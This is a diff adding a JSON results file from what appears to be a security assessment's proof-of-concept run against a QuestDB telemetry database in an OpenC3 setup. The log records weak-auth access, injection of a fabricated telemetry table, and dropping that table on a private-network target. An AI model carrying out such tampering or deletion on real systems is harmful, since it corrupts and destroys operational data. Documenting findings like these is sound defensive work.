@@ -1,0 +1,50 @@
+{
+  "poc_id": "POC-13",
+  "finding_id": "C-05",
+  "name": "QuestDB weak auth + data manipulation",
+  "mitre": [
+    "T1078.001",
+    "T1530",
+    "T1485",
+    "T1565.001"
+  ],
+  "sparta": [
+    "REC-0005.03",
+    "IMP-0004",
+    "IMP-0001"
+  ],
+  "started": "2026-04-23T10:23:26.799742",
+  "exfil": {},
+  "inject": {
+    "table": "poc13_canary",
+    "rows": 5,
+    "status": 200
+  },
+  "drop_ok": true,
+  "success": true,
+  "log": [
+    "[2026-04-23 10:23:26.799] POC-13 (C-05) — QuestDB HTTP exploit",
+    "[2026-04-23 10:23:26.799] Target: http://172.18.0.4:9000  user=openc3quest",
+    "[2026-04-23 10:23:26.799] ============================================================",
+    "[2026-04-23 10:23:26.799] PHASE A — QuestDB auth probe + table enumeration",
+    "[2026-04-23 10:23:26.799] ============================================================",
+    "[2026-04-23 10:23:26.809] [+] SELECT version() -> {'query': 'SELECT version()', 'columns': [{'name': 'version()', 'type': 'STRING'}], 'timestamp': -1, 'dataset': [['PostgreSQL 12.3, compiled by Visual C++ build 1914, 64-bit, QuestDB']], 'count': 1}",
+    "[2026-04-23 10:23:26.820] \n============================================================",
+    "[2026-04-23 10:23:26.820] PHASE B — Exfiltrate telemetry samples",
+    "[2026-04-23 10:23:26.820] ============================================================",
+    "[2026-04-23 10:23:26.821] \n============================================================",
+    "[2026-04-23 10:23:26.821] PHASE C — Create + inject fabricated telemetry table",
+    "[2026-04-23 10:23:26.821] ============================================================",
+    "[2026-04-23 10:23:26.861] [+] CREATE TABLE poc13_canary: ok=True",
+    "[2026-04-23 10:23:26.879] [+] /imp POST -> HTTP 200  {\"status\":\"OK\",\"location\":\"poc13_canary\",\"rowsRejected\":0,\"rowsImported\":5,\"header\":true,\"partitionBy\":\"DAY\",\"timestamp\":\"ts\",\"columns\":[{\"name\":\"ts\",\"type\":\"TIMESTAMP\",\"size\":8,\"errors\":0},{\"name\":\"t",
+    "[2026-04-23 10:23:26.887] [+] readback: 5 rows confirmed",
+    "[2026-04-23 10:23:26.887] \n============================================================",
+    "[2026-04-23 10:23:26.887] PHASE D — DROP POC table (proves no retention enforcement)",
+    "[2026-04-23 10:23:26.887] ============================================================",
+    "[2026-04-23 10:23:26.903] [+] DROP TABLE poc13_canary: ok=True  resp={'ddl': 'OK'}",
+    "[2026-04-23 10:23:26.903] \n============================================================",
+    "[2026-04-23 10:23:26.903] PHASE E — PostgreSQL wire access",
+    "[2026-04-23 10:23:26.903] ============================================================",
+    "[2026-04-23 10:23:26.904] [*] psycopg2 not installed — skipping PG wire test"
+  ]
+}
